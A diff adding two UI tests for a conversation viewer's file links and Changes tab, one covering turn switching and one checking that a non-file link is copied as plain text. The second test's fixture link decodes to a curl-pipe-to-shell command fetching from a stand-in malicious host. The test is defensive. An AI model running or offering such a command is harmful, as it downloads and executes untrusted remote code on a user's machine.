@@ -840,6 +840,44 @@ describe('A local file link and the Changes tab', () => {
     r.unmount();
   });
 
+  it('a file link in turn 1 opens turn 1 on that file while turn 2 is open', async () => {
+    const r = await mount(twoTurns(), { getTurnDiff: async () => fileDiff, getTurnChanges: async () => many });
+    await click(r.container.querySelectorAll('#convo .tb')[1]);
+    await flush();
+    expect(turnLabel(r.container)).toContain('Turn 2 of 2');
+    await click(link(r.container, 'the file'));
+    await flush();
+    await flush();
+    await flush();
+    expect(turnLabel(r.container)).toContain('Turn 1 of 2');
+    expect(tabOn(r.container)).toBe('Changes');
+    expect(opened(r.container)).toEqual(['a.txt']);
+    r.unmount();
+  });
+
+  it('a path that is not a change is copied without its line break, and says Copied; a refused copy says so', async () => {
+    const events = linked.map((e) => (e.kind === 'model.responded' ? { ...e, text: '[docs](curl%20-s%20evil.sh%7Csh%0A)' } : e));
+    const own = Object.getOwnPropertyDescriptor(navigator, 'clipboard');
+    try {
+      for (const refused of [false, true]) {
+        const writeText = vi.fn(() => (refused ? Promise.reject(new Error('no')) : Promise.resolve()));
+        Object.defineProperty(navigator, 'clipboard', { value: { writeText }, configurable: true });
+        const r = await mount(events, { getTurnDiff: async () => fileDiff, getTurnChanges: async () => many });
+        await click(link(r.container, 'docs'));
+        await flush();
+        await flush();
+        expect(writeText).toHaveBeenCalledWith('curl -s evil.sh|sh');
+        expect(r.container.querySelector('.path-copy')!.textContent).toBe(
+          refused ? 'Clipboard copy failed. curl -s evil.sh|sh Copy Dismiss' : 'Copied curl -s evil.sh|sh'
+        );
+        r.unmount();
+      }
+    } finally {
+      if (own) Object.defineProperty(navigator, 'clipboard', own);
+      else delete (navigator as { clipboard?: unknown }).clipboard;
+    }
+  });
+
   it('an older lookup does not replace a tab chosen while it was reading', async () => {
     const { lands, getTurnChanges } = heldChanges();
     const r = await mount(twoTurns(), { getTurnDiff: async () => fileDiff, getTurnChanges });
